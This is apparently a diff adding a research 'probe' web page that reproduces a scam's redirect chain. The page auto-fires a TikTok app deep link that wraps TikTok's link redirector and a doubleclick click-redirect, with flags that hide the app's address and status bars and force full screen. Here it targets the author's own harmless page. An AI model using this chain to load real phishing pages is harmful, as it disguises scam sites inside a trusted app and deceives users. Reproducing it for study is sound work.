@@ -1,0 +1,14 @@
+<!doctype html><html><head><meta name="viewport" content="width=device-width,initial-scale=1"><title>probe11</title></head>
+<body style="margin:0;background:#311;color:#fc9;font:13px monospace;padding:60px 12px 12px;word-break:break-all">
+<b>probe11: hop page (mirrors the scam's Shopify step, harmless)</b><pre id="o"></pre>
+<script>
+// Fires the same deep link shape the scam's landing page fired, pointing at our harmless probe10 page.
+var o = document.getElementById('o'); function log(m) { o.textContent += m + '\n'; }
+var E = encodeURIComponent;
+var dc = 'https://adclick.g.doubleclick.net/pcs/click?adurl=' + E('//k12lol.github.io/web-probe/p10.html');
+var inner = 'https://www.tiktok.com/link/v2?aid=1988&lang=en&scene=bio_url&target=' + E(dc);
+var H = '&use_spark=1&use_forest=1&trans_status_bar=1&disable_bounces=1&container_bg_color=00000000&loading_bg_color=00000000&hide_loading=1&width=100%25&height=100%25&radius=0&hide_nav_bar=1&hide_more=1&should_full_screen=1&isLinkFullScreen=1&landPageShowType=2&hide_status_bar=1&hide_title_bar=1&hide_bottom_nav_bar=1';
+var link = 'snssdk1233://webview?url=' + E(inner) + H;
+log('loaded ' + location.href); log('firing in 1.5 s: ' + link);
+setTimeout(function () { location.href = link; }, 1500);
+</script></body></html>
